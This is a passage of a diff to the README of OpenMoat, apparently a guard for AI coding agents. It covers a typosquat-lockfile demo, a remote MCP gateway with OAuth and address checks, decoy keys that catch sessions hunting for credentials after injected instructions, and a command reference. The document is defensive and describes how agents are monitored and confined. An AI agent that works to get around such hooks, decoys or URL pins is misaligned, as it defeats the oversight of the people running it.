+In a scratch folder, write a lockfile with a look-alike of `lodash` in it, then ask your
+agent to install from it:
+
+```bash
+mkdir -p /tmp/lock-demo && cd /tmp/lock-demo
+printf '{\n  "packages": {\n    "node_modules/lodahs": {\n      "version": "4.17.21"\n    }\n  }\n}\n' > package-lock.json
+claude "run npm ci"
+# OpenMoat: `npm ci` installs from `/tmp/lock-demo/package-lock.json`, which locks the npm
+# package `lodahs`, one typo or trick away from the popular `lodash` … (diff-package-near-miss, line 3)
+```
+
+The agent asks you before it runs `npm ci`; say no, and delete the folder. Without
+`lodahs` in the file, `npm ci` is decided as before.
 
 For rules and settings every machine of a team must have, the team publishes a signed
 bundle in a repository or a path its MDM tool manages, and each person joins it once.
@@ -1455,41 +1720,73 @@ $ openmoat audit export --session 9f2c…
 
   Its tool calls are refused, and a wrapped one does not start, until you accept it again.
 
-The gateway covers stdio servers, and remote servers you name (below). A remote (HTTP)
-server the agent reaches directly is checked by the hook alone, and its results are not
-kept for the flow check. Tool results reach the model as the server sent them (they mark
+The gateway covers stdio servers, and remote servers `openmoat mcp wrap` or you put
+behind it (below). A remote (HTTP) server the agent still reaches directly is checked by
+the hook alone, and its results are not kept for the flow check; `openmoat status` names
+each one. Tool results reach the model as the server sent them (they mark
 the session untrusted).
 
 ### Remote MCP servers
 
-Preview (ADR-127). A remote server (Streamable HTTP, `https://…/mcp`) can go through the
-same gateway as a stdio server: its tools and identity pinned, every call held for the
-hook's decision, every result checked. You name the server once in your own terminal;
-OpenMoat pins its URL and keeps its token in its own state directory, which the agents
-cannot read, and adds the token to each request itself. The agent's configuration holds
-only the command that starts the gateway, never the token.
+Preview (ADR-127, ADR-137). A remote server (Streamable HTTP, `https://…/mcp`, or the
+older HTTP+SSE transport) goes through the same gateway as a stdio server: its tools and
+identity pinned, every call held for the hook's decision, every result checked. OpenMoat
+pins its URL, keeps its token in its own state directory, which the agents cannot read,
+and adds the token to each request itself. The agent's configuration holds only the
+command that starts the gateway, `openmoat mcp remote`, never the token.
 
-```bash
-openmoat mcp login linear --url https://mcp.linear.app/mcp
-```
+Two steps, both in your own terminal:
 
-```text
-https://mcp.linear.app:443 issues tokens through: https://mcp.linear.app
-Token for `linear` (hidden; empty for a server without sign-in):
-OpenMoat will reach `linear` only at https://mcp.linear.app:443, adding the token to each request; the agent never holds the token.
-Pin it? [y/N] y
-Pinned. Point the agent's configuration for `linear` at the gateway:
-  {"command": "openmoat", "args": ["mcp", "remote", "--server", "linear", "--url", "https://mcp.linear.app/mcp"]}
-```
+1. **Put the gateway in the server's place.** `openmoat init` asks about every remote
+   server in the agents' own files, as it asks about stdio servers; `openmoat mcp wrap
+   <server>` does it later. It shows the change (`d` for the diff), backs the file up,
+   and pins the URL. The entry as it was, headers included, is kept where the agents
+   cannot read it, and `openmoat mcp unwrap <server>` puts it back.
 
-Then replace the server's `url` entry in the agent's MCP configuration with that stdio
-entry (`openmoat mcp wrap` does not rewrite remote entries yet), run `openmoat mcp
-accept`, start the agent, and accept the server's tools the first time it lists them.
+   ```text
+   · linear: the gateway does not send its headers on; if the server needs a sign-in, run `openmoat mcp login linear --url https://mcp.linear.app:443`
+   ✔ wrapped linear in ~/.claude.json
+   ```
+
+   `{"type": "http", "url": "https://mcp.linear.app/mcp", "headers": {…}}` became
+   `{"type": "stdio", "command": "/usr/local/bin/openmoat", "args": ["mcp", "remote",
+   "--server", "linear", "--host", "claude-code", "--url", "https://mcp.linear.app/mcp"]}`.
+   Each agent's own layout is read from its spec (ADR-137 lists them): Gemini CLI's
+   `httpUrl` and `url`, Antigravity's `serverUrl`, OpenCode's `type: remote`, Codex's
+   `url` in `config.toml`, and so on. goose and Hermes Agent keep theirs in YAML, which
+   OpenMoat does not rewrite: it names the keys to set and remove.
+
+2. **Sign in.** `openmoat mcp login` reads where the server's tokens come from and signs
+   you in there (OAuth, with PKCE): it prints an address, you open it in your browser and
+   sign in, and the browser comes back to OpenMoat on `127.0.0.1`.
+
+   ```bash
+   openmoat mcp login linear --url https://mcp.linear.app/mcp
+   ```
+
+   ```text
+   https://mcp.linear.app:443 issues tokens through: https://mcp.linear.app
+   OpenMoat will reach `linear` only at https://mcp.linear.app:443, adding the token you sign in for at https://mcp.linear.app to each request (and renewing it there); the agent never holds the token.
+   Pin it? [y/N] y
+   Open this address in your browser and sign in; OpenMoat waits up to 5 minutes on 127.0.0.1 for the answer:
+     https://mcp.linear.app/authorize?response_type=code&client_id=…&code_challenge=…&code_challenge_method=S256&state=…&resource=https%3A%2F%2Fmcp.linear.app%2Fmcp
+   ✔ signed in through https://mcp.linear.app
+   ```
+
+   Then start the agent, and accept the server's tools the first time it lists them
+   (`openmoat mcp accept linear`). When the token runs out, the gateway renews it on its
+   own, at the same token endpoint and for the same server. `--token` types a token
+   instead (an API key); `--no-token` is for a server without sign-in; `--client-id`
+   gives the client id an authorization server issued you, for one that does not
+   register clients itself.
+
+You can also do step 2 first and write the entry by hand: `openmoat mcp login` prints it.
 
 What the gateway checks before anything is sent:
 
 - the URL is the one you pinned (an agent that edits its configuration to another URL
-  gets every request refused, naming `openmoat mcp login`);
+  gets its tool calls denied and every request refused until you accept the change with
+  `openmoat mcp accept`, which pins the new URL and drops the old token);
 - `https`, or plain `http` only to `127.0.0.1` or `[::1]`; no user name or password in
   the URL; no address in an unusual notation (`2852039166`);
 - every address the name resolves to: loopback, private and shared (`100.64.0.0/10`)
@@ -1498,10 +1795,12 @@ What the gateway checks before anything is sent:
   connection goes to one of exactly the addresses checked;
 - no deny rule of your policy names the host; no redirect is followed.
 
-`openmoat mcp login` reads the server's sign-in metadata (RFC 9728, over `https`, through
-the same checks) to name where its tokens come from; it does not sign in for you. Get a
-token there (a personal API key or an OAuth access token) and type it at the prompt, or
-pass `--no-token` for a server without sign-in.
+The sign-in goes through the same checks, every address of it: the server's metadata,
+the authorization server's, the registration, the token and each renewal. Besides, the
+authorization server must name itself exactly as the server named it, offer PKCE with
+`S256`, come back with its own name (`iss`) when it says it does, and come back to
+exactly the address OpenMoat gave it with this sign-in's `state`; otherwise nothing it
+sent is used.
 
 #### Try it
 
@@ -1520,9 +1819,22 @@ echo '{"jsonrpc":"2.0","id":1,"method":"tools/list"}' | \
 openmoat mcp login demo --url http://127.0.0.1:9/mcp --forget         # undo
 ```
 
-Limits: no sign-in flow (you bring the token); Streamable HTTP only, not the older
-HTTP+SSE transport; no stream for messages the server starts on its own; no
-`Mcp-Param-*` headers; one connection per request ([LIMITS.md](LIMITS.md)).
+And the sign-in, against an MCP server with OAuth of your own on this machine, at port
+3000 here, once an allow rule of your policy names its address and port (`openmoat policy edit`,
+then an `allow` rule with `net: ["127.0.0.1:3000"]`):
+
+```bash
+openmoat mcp login local --url http://127.0.0.1:3000/mcp     # answer y, open the address
+openmoat mcp login local --url http://127.0.0.1:3000/mcp --forget   # undo
+```
+
+A server or authorization server at an address no rule names, such as `10.0.0.5` or
+`169.254.169.254`, is refused before any connection, with the address named.
+
+Limits: no Client ID Metadata Documents (an authorization server that offers neither them
+nor registration needs `--client-id`); no step-up sign-in for more scopes (run `openmoat
+mcp login … --scope`); no `Mcp-Param-*` headers; one connection per request
+([LIMITS.md](LIMITS.md)).
 
 ## If OpenMoat gets in your way
 
@@ -1534,14 +1846,14 @@ these takes one command in your own terminal (agents are denied all of them):
   agent's settings) changed behind OpenMoat's back. Run `openmoat`; it shows the change and
   asks whether to accept it (`openmoat doctor --accept` does the same).
 - **A call is denied** with rule `canary`: it read, changed or sent one of the decoy keys
-  you had `openmoat init` plant ([INSTALL.md](INSTALL.md#two-choices-init-offers-decoy-keys-and-sandboxed-start)).
+  you had `openmoat init --decoys` plant ([INSTALL.md](INSTALL.md#decoy-keys-and-sandboxed-start-off-unless-you-ask)).
   No real work does, so this is not OpenMoat in your way: something in that session went
   looking for keys, often an instruction in a page, a file or a tool result the agent read.
   `openmoat why --last` shows the call and `openmoat watch` the session; `openmoat status`
   keeps flagging it for a week. Nothing real was exposed. To stop planting decoys,
   `openmoat uninstall` deletes them.
 - **Typing an agent's name says `openmoat run` confines the agent to a project**: you
-  chose sandboxed start at `openmoat init`, and the shell is in your home folder. Start the
+  turned sandboxed start on (`openmoat init --sandboxed-start` or `openmoat confine`), and the shell is in your home folder. Start the
   agent in a project, or run the program the shim in `~/.moat/bin` names to start it
   without the sandbox there. `openmoat uninstall --hosts <agent>` removes its shim.
 - **An MCP server's tools are denied** with rule `mcp-server-changed`: its definition (in
@@ -1571,9 +1883,9 @@ these takes one command in your own terminal (agents are denied all of them):
   of that server's path. With another rule, the policy denies what the call's arguments
   name: the error message names the rule and the reason.
 - **A command you need keeps needing review**: `openmoat allow --last` for this session,
-  `openmoat allow --last --always` for good, or `openmoat edit` for a wider rule.
+  `openmoat allow --last --always` for good, or `openmoat policy edit` for a wider rule.
   **A command you need is denied**: deny rules win over every allow, so change or remove
-  the rule with `openmoat edit` (for a card-number false positive, narrow `card-egress`,
+  the rule with `openmoat policy edit` (for a card-number false positive, narrow `card-egress`,
   [POLICY.md](POLICY.md#44-personal-data-on-its-way-out) §4.4). Please also
   report it with the "False positive" issue template, so the default policy stops doing it.
 - **You need OpenMoat off right now**: `openmoat uninstall` takes OpenMoat out of every agent it
@@ -1687,42 +1999,45 @@ reads `~`. The file must not exist yet, and an agent cannot run it.
 
 | Command | Use it to |
 |---|---|
-| `openmoat` | see which agents are protected and today's decisions; answer drift, a policy update or the last review (terminal only) |
+| `openmoat` | see which agents are protected and today's decisions; answer drift, a policy update or the last review (terminal only); when nothing needs you, one tip line while decoy keys or sandboxed start are off and could be used here |
+| `openmoat tips [--off \| --on]` | print the home screen's tip; `--off` stops showing it there, `--on` shows it again |
 | `openmoat demo [--format json]` | see what your policy (or the default one) decides for a fixed list of example agent calls; nothing runs, no hook or file is touched |
-| `openmoat init [--hosts …] [--yes] [--dry-run] [--hooks-only] [--format text\|json] [--verbose] [--mcp-proxy [--mcp-no-sandbox] \| --no-mcp-proxy]` | install policy, lock and audit log, and pin the agents' MCP server definitions; asks before hooking each agent found (`--hosts`, `--yes` skip the questions), but not about an agent whose files already have everything; at a terminal also offers to run the stdio MCP servers through OpenMoat, showing the change first ([ADR-076](adr/ADR-076-hook-only-os-sandbox-and-mcp-startup.md)); `--no-mcp-proxy` opts out; `--verbose` also prints each file written with its hook entries, the backups and the files the lock pins. Over an existing lock without a person at a terminal, new and changed MCP servers are listed and left for `openmoat mcp accept`, the recorded binary, agent directories and search path are kept, and drift is refused. `--hooks-only` and `--format json`: [below](#init-for-scripts-hooks-only-and-json) |
+| `openmoat init [--hosts …] [--yes] [--dry-run] [--hooks-only] [--format text\|json] [--verbose] [--mcp-proxy [--mcp-no-sandbox] \| --no-mcp-proxy] [--decoys] [--sandboxed-start] [--strict]` | install policy, lock and audit log, and pin the agents' MCP server definitions; names the agents found and asks one question for all of them, `Protect them? [Y/n/d]` (`d` shows the diff of every file, `n` changes nothing; `--hosts`, `--yes` skip the question), leaving out an agent whose files already have everything; `--decoys` and `--sandboxed-start` turn on decoy keys and sandboxed start, which `init` never asks about, for a person at a terminal only ([INSTALL.md](INSTALL.md#decoy-keys-and-sandboxed-start-off-unless-you-ask)); `--strict` writes a new policy with `sandbox.strict: true`; at a terminal also offers to run the stdio MCP servers through OpenMoat, showing the change first ([ADR-076](adr/ADR-076-hook-only-os-sandbox-and-mcp-startup.md)); `--no-mcp-proxy` opts out; `--verbose` also prints each file written with its hook entries, the backups and the files the lock pins. Over an existing lock without a person at a terminal, new and changed MCP servers are listed and left for `openmoat mcp accept`, the recorded binary, agent directories and search path are kept, and drift is refused. `--hooks-only` and `--format json`: [below](#init-for-scripts-hooks-only-and-json) |
 | `openmoat uninstall [--hosts …] [--purge]` | remove OpenMoat's hooks and sandbox settings, restoring the backups (`--purge` also deletes `~/.moat`) |
 | `openmoat confine <agent>… \| --all` · `openmoat confine --off <agent>… \| --all` | make typing a hook-only agent's name start it in `openmoat run`'s sandbox, showing the protection score it gains · start it as before again; person-only; exit 64 when nothing could be done for the agents named ([above](#how-each-agent-is-protected), [ADR-108](adr/ADR-108-os-boundary-score-and-strict-mode.md) §8) |
-| `openmoat status [--format json]` · `openmoat doctor [--accept] [--verbose]` | check the installation and each agent's protection level · list drift and re-pin (`--verbose` lists every check with its paths, each agent's known gaps and where each sandbox is stricter or wider than the policy); `doctor` also prints the protection score of each `openmoat run` tier this system can start and of the hook alone ([above](#how-each-agent-is-protected)), the audit log's checkpoint public key and whether its newest checkpoint verifies ([signed checkpoints](#check-that-the-audit-log-was-not-changed)), and the other hooks waiting for `openmoat hooks accept` |
+| `openmoat status [--format json]` · `openmoat doctor [--accept [--accept-widening]] [--verbose]` | check the installation and each agent's protection level · list drift and re-pin, a changed policy shown as a diff and asked about first, a loosening only with `--accept-widening` ([above](#change-the-policy)) (`--verbose` lists every check with its paths, each agent's known gaps and where each sandbox is stricter or wider than the policy); `doctor` also prints the protection score of each `openmoat run` tier this system can start and of the hook alone ([above](#how-each-agent-is-protected)), the audit log's checkpoint public key and whether its newest checkpoint verifies ([signed checkpoints](#check-that-the-audit-log-was-not-changed)), and the other hooks waiting for `openmoat hooks accept` |
 | `openmoat doctor --bundle <file> [--bundle-events N]` | write one local file for a bug report: version, system, agents, policy findings, the checks and the last N decisions without their commands or paths; nothing is sent ([Report a bug](#report-a-bug)) |
 | `openmoat show [id] [--session …] [--since …] [--recent N]` | see events |
 | `openmoat watch [--host …] [--only deny\|review] [--session …] [--recent N] [--no-follow]` | follow the agents' calls live, one line each; reads the audit log only ([Watch the agents live](#watch-the-agents-live)) |
 | `openmoat why [--last \| <id> \| HH:MM[:SS]] [--format json]` | explain one deny or review: its rules and where they are, how the policy decides the call now, the context, and how to change it ([Why was this blocked?](#why-was-this-blocked)) |
 | `openmoat serve [--listen 127.0.0.1:<port>]` | see `status`, `show`, `report` and `why` in a browser on this machine: 127.0.0.1 only, a link with a token made for this run, read-only; person-only ([In a browser](#in-a-browser)) |
-| `openmoat replay --since today` · `openmoat report --since 7d` | per-session timeline · summary, with the sends after collecting outside the project per session and per active hour (the `collected` trigger, recorded only; packed files and private data written to a file are reviewed, `staging-egress`, [POLICY.md §4.5](POLICY.md#45-staging-data-sent-after-collection)) |
+| `openmoat replay --since today` · `openmoat report --since 7d` | per-session timeline · summary, with the sends after collecting outside the project per session and per active hour (the `collected` trigger; it, packed files and private data written to a file are reviewed, `staging-egress`, [POLICY.md §4.5](POLICY.md#45-staging-data-sent-after-collection)) |
 | `openmoat audit export [--since …] [--host …] [--session …]` | write events to stdout as JSON Lines with their chain hashes, for `audit verify` and `audit report` |
 | `openmoat audit verify <file> [--anchor <hash>] [--require-anchor]` | check an export without the database; print its head hash; without `--anchor` the result says "not anchored", and `--require-anchor` fails it; on the machine whose audit key made the lines, also check each line's MAC |
 | `openmoat audit anchor --git <repo>` · `--file <path>` | record the log's head outside it: a commit on `refs/moat/anchors` in that repository, or a line appended to that file; nothing is sent anywhere (terminal only) |
 | `openmoat audit verify --against <repo or file>` | check the log against every anchor recorded there; fails, naming the first anchor whose event is gone or changed |
-| `openmoat audit checkpoint [--new-key] [--format json]` | sign a checkpoint of the log now (C2SP signed note: tree size, Merkle root) with the audit signing key, made when missing; `--new-key` starts a new key and keeps the old one (terminal only) |
-| `openmoat audit verify [<file>] --checkpoint <file> --pubkey <key or file>` | check a signed checkpoint without the audit key: its signature, then that the export (or, with no file, this machine's log) still holds the events it covers, unchanged |
+| `openmoat audit checkpoint [--new-key] [--witness <url>] [--format json]` | sign a checkpoint of the log now (C2SP signed note: tree size, Merkle root) with the audit signing key, made when missing; `--new-key` starts a new key and keeps the old one; `--witness` has that witness cosign it, sending the checkpoint and a consistency proof only (terminal only) |
+| `openmoat audit witness add <name> <key>` · `remove <name>` · `list [--format json]` | the witness keys `audit verify` checks cosignatures with; `add` and `remove` terminal only |
+| `openmoat audit verify [<file>] --checkpoint <file> --pubkey <key or file>` | check a signed checkpoint without the audit key: its signature, then that the export (or, with no file, this machine's log) still holds the events it covers, unchanged, and each cosignature by a witness you added |
 | `openmoat audit report <file>…` | one report over verified exports from several machines |
 | `openmoat audit deliver status` · `test [--sink <id>]` · `flush` (each `[--format json]`) | live delivery to the sinks in `~/.moat/delivery.yaml`: each sink's progress and last failure · one test record to each sink · deliver now, resuming a paused sink; exit 64 when the file is not honoured, a test is not accepted or a flush stopped ([DELIVERY.md](DELIVERY.md)) |
 | `openmoat audit evidence [--since …] [--until …] [--host …] [--samples N] [--format json]` | evidence for a window per control of OWASP Top 10 for LLM Applications 2025, SOC 2 and ISO/IEC 27001:2022 Annex A: rules that fired, decisions by verdict, redacted samples, the chain head, and the policy, lock and protections now; evidence, not a certification ([COMPLIANCE.md](COMPLIANCE.md)) |
 | `openmoat audit stats [--since 7d] [--until …] [--host …] [--format json]` | how much OpenMoat got in the way over a window, per agent and over all: calls, p50/p95/p99 decision time and the same per guard phase ([example](#audit-stats-time-per-guard-phase)), verdicts and per 100 calls, calls approved or allowed later, the guard's own failures, and each agent's hook-failure facts; reads the log only ([DISTURBANCE.md](DISTURBANCE.md)) |
 | `openmoat allow --last [--always]` | turn the last `review` (a command or a file action) into a session grant (24 h; a command's only in the project it was held in) or a permanent rule for exactly that command or those paths |
+| `openmoat allow <call-id> [--always]` | the same for exactly one held call, by the id the agent's message, the approver's phone and the console show (`5be1c0`, up to all 32 characters); an unknown, expired or already answered id is refused ([A call needs review](#a-call-needs-review)) |
 | `openmoat allow "<command>" --host <id> --session <id> [--project <dir>]` | approve one exact command for one agent session, in the project of the current directory or `--project` |
 | `openmoat allow --site <host>` · `--dir <path>` · `--remove <id>` | allow a site or a directory until you remove it · take such a rule out again |
 | `openmoat allow … --for <duration>` · `openmoat allow --prune` | end an `--always`, `--site` or `--dir` rule after `30m`, `2h`, `3d`, `1w` (at most 366 days) · remove the rules whose time is up ([Change the policy](#change-the-policy)) |
 | `openmoat allowed [--format json]` | list what you allowed: standing rules (with when each ends, or `EXPIRED`), session grants still in force, trusted repositories, each with how to take it back |
 | `openmoat approvals connect <channel>` · `allow <channel>:<user-id>` · `listen` · `install` · `uninstall` · `wait <seconds>` · `status` · `test` · `remove <channel>:<user-id>` · `disconnect` | answer reviews from another device: a review is sent to the approvers you allow, and an approval runs that exact call once ([APPROVALS.md](APPROVALS.md)) |
-| `openmoat edit` | edit the policy in your editor; it is checked and the diff shown before anything changes |
+| `openmoat policy edit` | edit the policy in your editor; it is checked and the diff shown before anything changes |
 | `openmoat secret add gh` · `openmoat secret add <id> --host <host> --env <NAME>` | keep a token from the agent: it holds a placeholder, and OpenMoat sends the value to that host only (`--file <path>` reads it from a file, `--header <name>` names the request header) |
-| `openmoat secret add <id> … --tls-terminate [--allow 'METHOD /path']…` | also put the value into HTTPS to the host inside `openmoat run`, which decrypts it with its own CA, and only into the requests the rules name; any other request to the host is refused ([ADR-043](adr/ADR-043-tls-termination-for-brokered-secrets.md)) |
+| `openmoat secret add <id> … --tls-terminate [--allow 'METHOD /path']…` | also put the value into HTTPS to the host inside `openmoat run`, which decrypts it with its own CA, and only into the requests the rules name; any other request to the host is refused ([ADR-043](adr/ADR-043-tls-termination-for-brokered-secrets.md)); the standalone `openmoat proxy` does it for Claude Code sessions with `sandbox.proxy_tls_sessions: true` ([Use a token over HTTPS in Claude Code without `openmoat run`](#use-a-token-over-https-in-claude-code-without-openmoat-run)) |
 | `openmoat proxy ca init` | make the CA the proxy decrypts HTTPS with, for the hosts of `tls: terminate` secrets and of `requests:` entries without `hook_only` only (`openmoat run`'s proxy, and the standalone one for Claude Code sessions it gives the CA, [POLICY.md](POLICY.md) §2.3); shows what it covers and asks, then pins it. Again to rotate it or cover a new host. Person-only |
 | `openmoat secret list [--format json]` | each brokered secret's host, header and where its value is read from (never the value), and whether a deny rule keeps the agent from reading it there |
 | `openmoat trust [<repo>] [--revoke]` | let a repository's `.moat/policy.yaml` allow, until the file changes; it shows the file, its digest and every rule it adds, and asks `Trust this file? [y/N]` first |
-| `openmoat hooks list` | list the hook commands, plugin hooks, program-running settings and git programs the agents load besides OpenMoat's hook, and what waits for `openmoat hooks accept`; exits 64 while something waits |
-| `openmoat hooks accept` | review each new or changed one, with the shell classifier's verdict, and record it; until then `openmoat status` names it, and the calls of the agent that loads it are denied when that verdict is deny (held for review for any, with `hooks.foreign: hold`) ([ADR-109](adr/ADR-109-foreign-hook-ledger-and-fail-safe-hooks.md)) |
+| `openmoat hooks list` | list the hook commands, plugin hooks, program-running settings, plugins and extensions, and git programs the agents load besides OpenMoat's hook, and what waits for `openmoat hooks accept`; exits 64 while something waits |
+| `openmoat hooks accept` | review each new or changed one, with the shell classifier's verdict, and record it; until then `openmoat status` names it, and under the default policy's `hooks.foreign: hold` the calls of the agent that loads it are held for review (a git program: every agent's commands), denied when that verdict is deny ([ADR-109](adr/ADR-109-foreign-hook-ledger-and-fail-safe-hooks.md), [ADR-138](adr/ADR-138-foreign-hooks-held-by-default.md)) |
 | `openmoat gate setup` · `openmoat gate status` · `openmoat gate remove` | turn on, check or turn off the code from your authenticator app that every command loosening the policy then asks for ([above](#ask-for-a-code-before-anything-is-loosened), [ADR-117](adr/ADR-117-loosening-possession-gate.md)) |
 | `openmoat agent-account setup` · `openmoat agent-account status` · `openmoat agent-account remove` | Windows: make, check (exit 1 on drift) or remove the local account `openmoat run` starts agents as, so Windows refuses their reads of what the policy denies and every connection but the proxy's too; setup and remove need an administrator terminal and a person, and ask for the gate's code when it is set up ([above](#run-the-agent-as-its-own-windows-account), [ADR-129](adr/ADR-129-windows-agent-account.md)). Elsewhere each exits 64 |
 | `openmoat mcp accept [<server>]` | review a changed or new MCP server definition, or tools `openmoat mcp proxy` holds, and accept them; until then that server's tool calls are refused |
@@ -1737,9 +2052,11 @@ reads `~`. The file must not exist yet, and an agent cannot run it.
 | `openmoat policy trust-key <key.pub> --name <who>` | trust an SSH public key to sign policy packs (and signed repository policies, where the policy asks for them); signatures are made with `ssh-keygen -Y sign -n openmoat-pack` for a pack and `-n openmoat-repo-policy` for a repository policy |
 | `openmoat policy install <pack.yaml> [--sig <file>] [--name <name>]` · `openmoat policy remove <name>` | install a signed policy pack after its signature verifies; its rules apply as `pack:<name>:<id>` · take it out again |
 | `openmoat team join <folder> --signer "<name> <type> <base64>"` · `team update [<folder>]` · `team leave` | install a team's signed bundle as a layer over your policy that only narrows: its deny and review rules (`team:<team>:<file>:<id>`) and the settings it requires · install its newer bundle (a higher `serial`, verified against the team's key; a change that widens waits for your answer) · remove it after showing what that widens; person-only ([TEAM.md](TEAM.md)) |
+| `openmoat cloud enrol <org> [--pair <code>] [--org-key <file>] [--api <url>] [--no-browser]` · `cloud status [--check] [--format json]` · `cloud leave` | sign this machine in to your organisation's OpenMoat Cloud: with `--pair`, the command its onboarding page shows, approved on that page, with no browser and no question, after which sending starts at once (the command accepts only the sink it wrote, ADR-163); otherwise with a code you confirm in the browser. Keep its token and the organisation key (sent by Cloud for Personal and Teams, installed by your admin for Business and Enterprise, or `--org-key`) where agents cannot read them, and add a Cloud sink (metadata only) that, joined in a browser, sends once you run `doctor --accept`; `--api` (or `OPENMOAT_CLOUD_API`) names a Cloud of your own, as its console's command shows · whether it is enrolled, what it shares, when it last sent and how long ago, or that Cloud refuses its token (revoked or expired) with the next step; `--check` asks Cloud about the token now · revoke the token and remove the sink, the token and the key; `enrol` and `leave` are person-only ([DELIVERY.md](DELIVERY.md#openmoat-cloud)) |
 | `openmoat inventory [--format json\|ocsf]` · `--check <folder> [--format json]` · `--deliver` | this machine's agents, versions, hooks and their liveness, protection levels and scores, MCP servers with pins and package releases, policy and team, lock and latest checkpoint, redacted; reads files only · exit 1 when the machine differs from what the team's bundle requires, 64 when the bundle does not verify · send the OCSF events to the delivery sinks that say `inventory: true` ([TEAM.md](TEAM.md#inventory)) |
 | `openmoat sandbox show` · `openmoat sandbox sync` | see the host sandbox settings the policy compiles to · write and re-pin them for the agents whose hook is installed |
 | `openmoat bench [--host …] [--hook <command>] [--verbose] [--format json]` | send the bundled MoatBench scenarios to OpenMoat in a throwaway home, or to any hook command with `--hook` and `--host`, and print the scorecard; the scenarios' commands never run ([MOATBENCH.md](MOATBENCH.md#reproduce-it-openmoat-bench)) |
+| `openmoat bench --calls <FILE\|-> --host <host> [--scratch-dir DIR]` | read tool calls as JSON lines (`{"session": "s", "shell": "…"}`, also `read`, `write`, `edit`, `fetch`, `mcp`; `{"reset": true}` for a new throwaway home), send each through `openmoat guard` as the host's hook payload in its session, and print one JSON line per call with the verdict, rules and what the host does; the calls never run. The outside benchmarks' session-driven run uses it ([BENCHMARKS.md](BENCHMARKS.md#session-driven-run-built-not-yet-published), ADR-145) |
 | `openmoat bench --report [--host …] [--scratch-dir DIR] [--format json\|markdown]` | the proof report: each security promise per layer (policy decision, host model from OpenMoat's golden payloads, real host, OS sandbox, network boundary) as PASS, FAIL or NOT TESTED HERE with the reason; the OS rows run the attacks under `openmoat run` in the throwaway home; exits 1 when an exercised layer fails ([MOATBENCH.md](MOATBENCH.md#proof-report-openmoat-bench---report)) |
 | `openmoat run … --listen PORT -- <agent>` | let the agent serve one TCP port on loopback alone, such as OpenClaw's Gateway: it may bind no other port or address and still connects only to the proxy; on Linux the port is forwarded from this machine's `127.0.0.1` into the sandbox's network; refused on Linux without a network namespace and on Windows ([SANDBOX.md](SANDBOX.md#openclaw-under-openmoat-run)) |
 | `openmoat run [--isolate\|--no-isolate] [--write PATH]… [--netns auto\|require] [--scrub-env] [--env NAME]… [--verbose] -- <agent> [args]` | run an agent in a sandbox generated from the policy; `--scrub-env` passes on only an allowlist of your environment for this run, as `sandbox.env: scrubbed` does for every run, and `--env NAME` passes one more inherited variable on when the environment is scrubbed ([POLICY.md §9.6](POLICY.md#96-the-environment-openmoat-run-passes-on-sandboxenv)) (macOS, Linux; on Windows a preview tier that refuses writes outside the project, the temp directory and `--write` paths with a write-restricted token and ends the agent's processes with a job, while reads and the network are not held by the OS and batch files are not started, [SANDBOX.md](SANDBOX.md#openmoat-run-on-windows-preview)); on Linux the Isolated tier (bubblewrap: only the project, the read roots and temp) is the default where bubblewrap works, and elsewhere it says why and starts the Lightweight tier, which covers less of the project (without bubblewrap it is granted entry by entry and nothing can be created at its top, ADR-090); `--isolate` refuses instead of falling back, `--no-isolate` starts the Lightweight tier and records it in the audit log ([SANDBOX.md](SANDBOX.md#which-tier-openmoat-run-starts)); `--netns=require` refuses to start on Linux where the agent cannot get a network namespace of its own, instead of restricting its network by port only ([SANDBOX.md](SANDBOX.md)); with `sandbox.strict: true` in your policy it starts only with its whole protection score, refusing (exit 64) before anything starts and stopping the agent when the check after the start cannot confirm a feature ([POLICY.md §9.7](POLICY.md#97-strict-mode-sandboxstrict)) |
@@ -1747,7 +2064,7 @@ reads `~`. The file must not exist yet, and an agent cannot run it.
 | `openmoat run … --print-boundary [--format json] -- <agent>` | print the sandbox boundary this run would start with and start nothing: the tier asked for and the one that starts, each downgrade with why, the network mode, the Landlock ABI, whether tool commands get the relay token, which inherited variables pass and which are withheld (names only, ADR-105), and each restriction's available / configured / applied / tested, and the protection score (`score`: the kernel features in force, weighted to 100, each missing one named, ADR-108); with `sandbox.strict: true` it prints the plan and then refuses, exit 64, when the score is not whole; every run writes the same record, completed by the check after the agent started, to the audit log (`run-boundary`), and on Linux stops an agent whose `/proc` status lacks `NoNewPrivs: 1` or `Seccomp: 2` ([SANDBOX.md](SANDBOX.md#the-runs-boundary-record), [ADR-089](adr/ADR-089-run-boundary-record.md)) |
 | `openmoat snapshot` · `--list [--format json]` · `--prune` | take a snapshot of the project's files · list them with what each left out · remove those past the retention (50 per project, 14 days); refused when an agent started it ([Put the project's files back](#put-the-projects-files-back)) |
 | `openmoat restore [<id>] [--patch] [-- <path>…]` | put the project's files back as a snapshot holds them, by default the newest one `openmoat run` took before its agent started: takes an undo snapshot, shows each change and asks first; person-only ([ADR-085](adr/ADR-085-workspace-snapshot-and-restore.md)) |
-| `openmoat proxy [--listen 127.0.0.1:<port>]` | run the egress proxy on its own; it serves only requests with a session credential (Claude Code's sessions get one from their `SessionStart` hook) unless `sandbox.proxy_serve_without_credential` is set; an allowed host is reached on ports 443 and 80 unless a `net` or `fetch` rule names `host:port`, and a plain-HTTP secret goes to port 80 unless it sets `port` ([POLICY.md](POLICY.md#52-openmoat-proxy)) |
+| `openmoat proxy [--listen 127.0.0.1:<port>]` | run the egress proxy on its own; it serves only requests with a session credential (Claude Code's sessions get one from their `SessionStart` hook) unless `sandbox.proxy_serve_without_credential` is set; with `sandbox.proxy_tls_sessions: true` it puts `tls: terminate` secrets into the HTTPS of Claude Code sessions given its CA, and says which hosts at start-up; an allowed host is reached on ports 443 and 80 unless a `net` or `fetch` rule names `host:port`, and a plain-HTTP secret goes to port 80 unless it sets `port` ([POLICY.md](POLICY.md#52-openmoat-proxy)) |
 | `openmoat proxy install` · `uninstall` · `status [--format json]` | run `openmoat proxy` as a user service (macOS launchd user agent, Linux systemd user unit) so it stays up; `status` reports not installed / stopped / running / drift-blocked / crashlooping. `install` and `uninstall` are person-only: run them in a terminal of your own. Not supported on Windows yet (#272) |
 | `openmoat guard --host <id> --home <dir>` | the hook entry point; agents call it, you do not. `--home` is the state directory `openmoat init` wrote into the hook; a `MOAT_HOME` that names another one makes it deny. OpenMoat's plugins also run it with `--heartbeat` as they load ([above](#did-the-agent-load-openmoats-plugin)) |
 
@@ -1762,20 +2079,32 @@ proxy but does not reach the server: the server sees its input close.
 ### `audit stats`: time per guard phase
 
 Each call's audit row records how long `openmoat guard` spent in each of its phases
-(reading the call, checking the policy lock, loading the policy, deciding, reading the
-session's earlier calls, writing the session cache and the audit log). `openmoat audit
-stats` prints a table of them after the per-agent table:
